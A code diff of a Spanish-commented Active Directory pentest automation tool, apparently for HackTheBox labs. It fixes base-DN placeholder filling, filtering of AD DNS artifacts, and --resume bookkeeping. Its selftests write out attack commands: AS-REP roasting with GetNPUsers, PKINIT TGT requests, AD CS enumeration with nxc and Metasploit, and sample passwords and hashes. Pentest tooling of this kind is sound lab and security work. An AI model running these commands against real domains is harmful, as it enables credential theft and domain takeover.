+                                     "GetNPUsers DOMINIO/USER:PASS -request"]}]
+    _fill_domain_placeholder(_h1fp, "tombwatcher.htb")
+    assert "-b 'DC=tombwatcher,DC=htb'" in _h1fp[0]["next"][0], _h1fp[0]["next"][0]
+    assert "DC=LOCAL" not in _h1fp[0]["next"][0] and "<BASEDN>" not in _h1fp[0]["next"][0]
+    assert _h1fp[0]["next"][1] == "GetNPUsers tombwatcher.htb/USER:PASS -request"   # DOMINIO suelto sigue bien
 
     # ═══════════════════════════ 2.10.0 — selftests (otras herramientas del estilo) ═══════════════════════════
 
@@ -27471,10 +27710,18 @@ def selftest():
     assert "DOMAIN_SID-500" not in _rq2
     assert _pk2.startswith("gettgtpkinit.py -cert-pfx john.pfx corp.local/john john.ccache")   # .pfx del propio usuario
 
-    # G3 enum AD CS por LDAP sin certipy
-    _alc = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "inlanefreight.local")
+    # G3 enum AD CS por LDAP sin certipy — con la credencial REAL rellenada (H5: nada de '-p PASS'
+    # literal que no autentica; el secreto va en la línea nxc y en LDAPPassword de msf).
+    _alc = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "inlanefreight.local", "-p Mach1ne!")
     assert len(_alc) == 3 and any("pKICertificateTemplate" in c for c in _alc)
     assert any("DC=inlanefreight,DC=local" in c for c in _alc) and any("-M adcs" in c for c in _alc)
+    assert any("-u wwhite -p Mach1ne! -M adcs" in c for c in _alc), _alc          # nxc: credencial real, no 'PASS'
+    assert any("set LDAPPassword Mach1ne!" in c for c in _alc), _alc              # msf: contraseña real
+    assert not any("-p PASS" in c for c in _alc), _alc                            # ningún placeholder sin rellenar
+    # Con hash ('-H …') la línea msf no puede usar contraseña → deja el placeholder PASS, pero nxc sí lo usa
+    _alc_h = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "corp.local", "-H aad3b435b51404eeaad3b435b51404ee")
+    assert any("-H aad3b435b51404eeaad3b435b51404ee -M adcs" in c for c in _alc_h), _alc_h
+    assert any("set LDAPPassword PASS" in c for c in _alc_h), _alc_h
 
     print("selftest OK")
 
@@ -28065,6 +28312,13 @@ def _make_hostname_symlinks(outdir, folder, domains):
     for d in domains:
         if base_domain(d) == d:          # dominio base compartido: no lo symlinkeamos
             continue
+        # F6 (operador real, tombwatcher): los artefactos DNS que AD crea solo (DomainDnsZones,
+        # ForestDnsZones, _msdcs…) NO son hosts reales — son particiones LDAP que resuelven al
+        # propio DC. Dejaban carpetas-symlink fantasma (htb/domaindnszones.tombwatcher.htb/ …) que
+        # parecían objetivos aparte. Ya se excluyen del título del informe y de los vhosts; aquí
+        # también. (Siguen en la línea /etc/hosts, que es información válida y no crea carpetas.)
+        if _is_ad_dns_artifact(d):
+            continue
         link = Path(outdir) / d
         try:
             if link.is_symlink():
@@ -28100,8 +28354,15 @@ def _fill_domain_placeholder(footprints, domain):
     suelta, para que ambas acaben igual de limpias."""
     if not domain:
         return
+    # <BASEDN>: el base DN LDAP partido por componentes (tombwatcher.htb → DC=tombwatcher,DC=htb),
+    # NO el dominio con puntos. Un next-step de Kerberoast manual emitía '-b DC=DOMINIO,DC=LOCAL'
+    # que el reemplazo ciego de 'DOMINIO' dejaba en 'DC=tombwatcher.htb,DC=LOCAL' → ldapsearch
+    # responde 'No such object' (bug real visto en vivo). Se resuelve ANTES que las formas de
+    # DOMINIO y no contiene 'DOMINIO', así que no interfiere con los reemplazos de abajo.
+    base_dn = ",".join(f"DC={p}" for p in domain.split(".") if p)
     for fpr in footprints:
-        fpr["next"] = [n.replace("<DOMINIO>", domain).replace("DOMINIO", domain) for n in fpr["next"]]
+        fpr["next"] = [n.replace("<BASEDN>", base_dn).replace("<DOMINIO>", domain).replace("DOMINIO", domain)
+                       for n in fpr["next"]]
 
 
 def _fill_netbios_placeholder(footprints, name):
@@ -28431,6 +28692,13 @@ def _norm_fp(f):
         f.setdefault(k, [])
     f.setdefault("proto", "")
     f.setdefault("title", (f.get("proto") or "").upper())
+    # Restaura el enlace hallazgo→comando persistido por _fp_for_json ('cmd_for' → '_cmd_for'), para
+    # que quick_wins vuelva a enseñar EL comando de cada hallazgo (su credencial correcta) y no caiga
+    # a injertar el primer-N del pool en un --resume que reutiliza este footprint. Si viene de una
+    # versión vieja sin 'cmd_for', no hay nada que restaurar (el fallback de siempre).
+    cf = f.pop("cmd_for", None)
+    if cf and not f.get("_cmd_for"):
+        f["_cmd_for"] = cf
     return f
 
 
@@ -28475,6 +28743,13 @@ def _merge_creds_provided_footprint(old, new):
     merged["next"] = list(new.get("next", [])) + [n for n in old.get("next", []) if n not in seen_next]
     merged["missing"] = sorted(set(old.get("missing", [])) | set(new.get("missing", [])))
     merged["ports"] = sorted(set(old.get("ports", [])) | set(new.get("ports", [])))
+    # Enlace hallazgo→comando: combina el de OLD (recargado del JSON, restaurado por _norm_fp) con el
+    # de NEW (recién calculado) — NEW gana en conflicto. Sin esto, un hallazgo que viene SOLO del run
+    # anterior (p. ej. una credencial que ya no se re-probó) perdería su comando vinculado y
+    # quick_wins injertaría el de otra credencial del protocolo (misma raíz que el bug de --resume).
+    _old_cf, _new_cf = old.get("_cmd_for") or {}, new.get("_cmd_for") or {}
+    if _old_cf or _new_cf:
+        merged["_cmd_for"] = {**_old_cf, **_new_cf}
     return merged
 
 
@@ -28879,10 +29154,19 @@ def run_one(ip, name, args, folder=None):
     # barrido omitido, sin credencial) — para que un informe con pocos hallazgos no se lea como
     # 'objetivo limpio'. Otro footprint meta; se añade antes de render_footprint para que viaje al
     # informe/JSON como una sección propia.
+    # Si un escáner web ya dejó hallazgos (de este run o recargados de un --resume anterior), NO lo
+    # marques como "no lanzado": el flag del run ACTUAL puede estar en False tras un --resume aunque
+    # el escaneo se hiciera antes — así se evita la contradicción "Nikto 80: 19 ítems" + "No se lanzó
+    # nikto" en el MISMO informe (H4). Se deriva de prefijos estables de cada finding.
+    _fnd_txt = [str(t) for fp in footprints for _s, t in fp.get("findings", [])]
     _cov_fp = _coverage_ledger(services,
                                has_creds=bool(args.user or args.user_list or args.creds_file),
-                               crawl=CRAWL, nikto=NIKTO, cms_scan=CMS_SCAN, nuclei=NUCLEI,
-                               fuzz=not args.no_fuzz, udp=args.udp)
+                               crawl=CRAWL,
+                               nikto=NIKTO or any(t.startswith("Nikto ") for t in _fnd_txt),
+                               cms_scan=CMS_SCAN or any(t.startswith("WPScan ") for t in _fnd_txt),
+                               nuclei=NUCLEI or any(t.startswith("Nuclei ") for t in _fnd_txt),
+                               fuzz=(not args.no_fuzz) or any(t.startswith("ffuf ") for t in _fnd_txt),
+                               udp=args.udp)
     if _cov_fp:
         footprints.append(_cov_fp)
     render_footprint(footprints)
@@ -28931,6 +29215,12 @@ def run_one(ip, name, args, folder=None):
     vhost_names = _parse_hostnames(args.vhost_names) if args.vhost_names else []
     if vhost_names:
         domains = sorted(set(domains) | set(vhost_names))
+    # DomainDnsZones/ForestDnsZones/_msdcs son particiones DNS que AD autogenera (apuntan al propio
+    # DC): NO son hostnames de máquinas ni vhosts. Pueden colarse aquí desde discover_domains (al
+    # parsear el base DN 'DC=DomainDnsZones,…') o desde los subdominios activos. Se filtran de la
+    # lista única para que no aparezcan en "hostnames detectados", /etc/hosts, los symlinks ni el
+    # fuzzing de vhosts (F6/H2). El dominio base y 'dc.<dom>' no son artefactos y sobreviven.
+    domains = [d for d in domains if not _is_ad_dns_artifact(d)]
     if domains:
         info("Dominios/hostnames detectados: " + ", ".join(domains))
         print(f"    {C_GREY}# /etc/hosts:{C_RESET}  {ip} {' '.join(domains)}")
@@ -29059,6 +29349,14 @@ def run_one(ip, name, args, folder=None):
                         web_hits[p["port"]] = hits
                         wfpr = by_port_web.get(p["port"])
                         if wfpr is not None:
+                            # Idempotente ante --resume: el footprint 'web' se recarga de
+                            # findings.json CON sus hallazgos ffuf de la pasada anterior; sin esto,
+                            # cada pasada re-extendía y el MISMO 'ffuf 80: N ruta(s)…' salía
+                            # duplicado 2-3× (H3). Se quitan los ffuf previos de ESTE puerto y se
+                            # reponen con los frescos.
+                            _ffp = f"ffuf {p['port']}:"
+                            wfpr["findings"] = [fnd for fnd in wfpr["findings"]
+                                                if not str(fnd[1]).startswith(_ffp)]
                             wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits))
                         _write_report(preliminary=True, quiet=True)   # informe en vivo: crece con cada puerto
                         info(f"{tag} — {sanitize(version_str(p)) or p['name'] or '?'}  (-e {e})")
